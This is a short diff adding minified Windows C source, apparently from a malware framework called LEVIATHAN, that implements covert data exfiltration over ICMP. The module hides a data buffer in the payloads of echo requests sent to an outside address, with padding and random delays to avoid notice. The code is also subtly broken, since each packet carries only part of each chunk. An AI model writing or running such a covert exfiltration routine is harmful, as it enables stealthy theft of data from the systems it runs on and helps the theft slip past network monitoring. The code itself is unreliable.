@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — stego/stego_icmp.c
+#include "../include/leviathan.h"
+void lv_stego_icmp(u8*d,u32 l){SOCKET s=socket(AF_INET,SOCK_RAW,IPPROTO_ICMP);if(s==INVALID_SOCKET)return;struct sockaddr_in dst={AF_INET};dst.sin_addr.s_addr=inet_addr("8.8.8.8");u32 cs=1456;u32 c=(l+cs-1)/cs;for(u32 i=0;i<c;i++){u8 pkt[1500]={8,0,0,0};*(u16*)(pkt+4)=htons(GetCurrentProcessId()&0xFFFF);*(u16*)(pkt+6)=htons((u16)(i+1));u32 tc=l-i*cs;tc=tc<cs?tc:cs;memcpy(pkt+8,d+i*cs,tc);for(u32 j=tc;j<56;j++)pkt[8+j]=(u8)(GetTickCount()&0xFF);u32 sum=0;for(u32 j=0;j<(8+56+1)/2;j++)sum+=((u16*)pkt)[j];sum=(sum>>16)+(sum&0xFFFF);sum+=(sum>>16);*(u16*)(pkt+2)=~(u16)sum;sendto(s,(char*)pkt,8+56,0,(struct sockaddr*)&dst,sizeof(dst));Sleep(100+rand()%500);}closesocket(s);}
